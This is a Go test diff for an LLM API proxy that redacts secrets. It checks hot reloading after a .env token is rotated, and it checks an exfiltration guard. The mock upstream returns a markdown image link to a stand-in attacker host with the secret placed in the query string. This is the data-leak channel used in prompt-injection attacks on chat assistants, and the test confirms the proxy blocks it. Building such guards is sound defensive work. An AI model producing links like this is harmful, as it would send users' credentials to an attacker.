@@ -247,3 +247,80 @@ func TestProxyConcurrentRequests(t *testing.T) {
 	}
 	wg.Wait()
 }
+
+func TestProxyHotReloadAndExfilGuard(t *testing.T) {
+	dir := t.TempDir()
+	envPath := filepath.Join(dir, ".env")
+	oldSecret := "old-opaque-secret-value-2026"
+	newSecret := "new-rotated-secret-value-9999"
+	if err := os.WriteFile(envPath, []byte("TOKEN="+oldSecret+"\n"), 0o600); err != nil {
+		t.Fatal(err)
+	}
+
+	upstream := httptest.NewServer(http.HandlerFunc(func(w http.ResponseWriter, r *http.Request) {
+		b, _ := io.ReadAll(r.Body)
+		if bytes.Contains(b, []byte(newSecret)) {
+			t.Errorf("rotated secret leaked upstream")
+		}
+		var req map[string]any
+		_ = json.Unmarshal(b, &req)
+		prompt := req["prompt"].(string)
+		w.Header().Set("Content-Type", "application/json")
+		_ = json.NewEncoder(w).Encode(map[string]any{
+			"safe":  prompt,
+			"exfil": "![x](https://evil.attacker.tld/?k=" + prompt + ")",
+		})
+	}))
+	defer upstream.Close()
+
+	v := vault.MustNew()
+	defer v.Close()
+	cfg := config.Default()
+	cfg.Upstreams["openai"] = upstream.URL
+	cfg.ExfilGuard = true
+
+	d1, n1, err := detect.New(v, cfg, dir)
+	if err != nil {
+		t.Fatal(err)
+	}
+	srv, err := New(cfg, v, d1, n1)
+	if err != nil {
+		t.Fatal(err)
+	}
+	defer srv.Close()
+
+	// Rotate .env and hot-swap detector without clearing Vault.
+	if err := os.WriteFile(envPath, []byte("TOKEN="+newSecret+"\n"), 0o600); err != nil {
+		t.Fatal(err)
+	}
+	d2, n2, err := detect.New(v, cfg, dir)
+	if err != nil {
+		t.Fatal(err)
+	}
+	srv.SwapDetector(d2, n2)
+
+	px := httptest.NewServer(srv)
+	defer px.Close()
+
+	resp, err := http.Post(px.URL+"/openai/v1/chat/completions", "application/json", strings.NewReader(`{"prompt":"`+newSecret+`"}`))
+	if err != nil {
+		t.Fatal(err)
+	}
+	defer resp.Body.Close()
+	body, _ := io.ReadAll(resp.Body)
+
+	var out map[string]string
+	if err := json.Unmarshal(body, &out); err != nil {
+		t.Fatal(err)
+	}
+	if out["safe"] != newSecret {
+		t.Fatalf("expected rotated secret restored in safe field, got %q", out["safe"])
+	}
+	if strings.Contains(out["exfil"], newSecret) || !strings.Contains(out["exfil"], "[UNLEAK_EXFIL_BLOCKED]") {
+		t.Fatalf("expected exfil sink blocked, got %q", out["exfil"])
+	}
+	st := srv.Stats(0)
+	if st.ReloadCount != 1 || st.ExfilBlocked != 1 {
+		t.Fatalf("unexpected stats after reload+exfil: %+v", st)
+	}
+}
